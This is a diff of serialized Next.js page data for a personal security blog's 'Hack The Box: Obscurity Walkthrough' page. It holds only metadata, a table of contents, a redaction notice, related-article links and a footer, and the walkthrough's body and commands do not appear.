tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-2b:T59a,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/#article","headline":"Hack The Box: Obscurity Walkthrough","description":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and argument injection in his sudoed BetterSSH script selected root as the execution user.","url":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/","datePublished":"2026-06-11T12:28:32.000Z","dateModified":"2026-06-11T12:28:32.000Z","wordCount":3263,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/6c5a33d5515bef07ca9ed3c33aefb71993b86d63/HTB-Obscurity.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Obscurity Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}]}]}16:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2b"}}]
-17:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
-18:["$","$L2c",null,{"children":["$","$1e",null,{"name":"Next.MetadataOutlet","children":"$@2d"}]}]
-1f:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}]
+<hr>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L28",null,{"children":["$","$L2a",null,{"headings":[{"id":"background","label":"Background"},{"id":"step-1-initial-reconnaissance-nmap","label":"Step 1: Initial Reconnaissance (Nmap)"},{"id":"step-2-web-enumeration","label":"Step 2: Web Enumeration"},{"id":"step-3-discovering-the-secret-directory","label":"Step 3: Discovering the Secret Directory"},{"id":"step-4-source-code-analysis","label":"Step 4: Source Code Analysis"},{"id":"step-5-exploiting-python-exec-injection","label":"Step 5: Exploiting Python exec() Injection"},{"id":"step-6-stabilizing-the-shell","label":"Step 6: Stabilizing the Shell"},{"id":"step-7-post-exploitation-enumeration","label":"Step 7: Post-Exploitation Enumeration"},{"id":"step-8-cryptographic-analysis-known-plaintext-attack","label":"Step 8: Cryptographic Analysis (Known-Plaintext Attack)"},{"id":"step-9-privilege-escalation-to-robert","label":"Step 9: Privilege Escalation to robert"},{"id":"step-10-root-privilege-escalation","label":"Step 10: Root Privilege Escalation"},{"id":"alternative-root-paths","label":"Alternative Root Paths"},{"id":"lessons-learned","label":"Lessons Learned"},{"id":"complete-command-reference","label":"Complete Command Reference"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/6c5a33d5515bef07ca9ed3c33aefb71993b86d63/HTB-Obscurity.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$2","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 6c5a33d5515b",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"3 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2b"}}]]}]
+14:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-ophiuchi-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-ophiuchi-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Ophiuchi Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-ransom-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-ransom-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Ransom Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
+15:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+2c:T59a,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/#article","headline":"Hack The Box: Obscurity Walkthrough","description":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and argument injection in his sudoed BetterSSH script selected root as the execution user.","url":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/","datePublished":"2026-06-11T12:28:32.000Z","dateModified":"2026-06-11T12:28:32.000Z","wordCount":3264,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/6c5a33d5515bef07ca9ed3c33aefb71993b86d63/HTB-Obscurity.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Obscurity Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}]}]}16:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2c"}}]
+17:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/096f4e30bf4f349c.css","precedence":"next"}]
+18:["$","$L2d",null,{"children":["$","$1e",null,{"name":"Next.MetadataOutlet","children":"$@2e"}]}]
+1f:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}]
 20:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
 21:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
 22:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
 23:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-24:["$","$L2e","40",{}]
+24:["$","$L2f","40",{}]
 27:true
 7:300
-2d:null
+2e:null
 7:C
 26:0
 9:"$undefined"
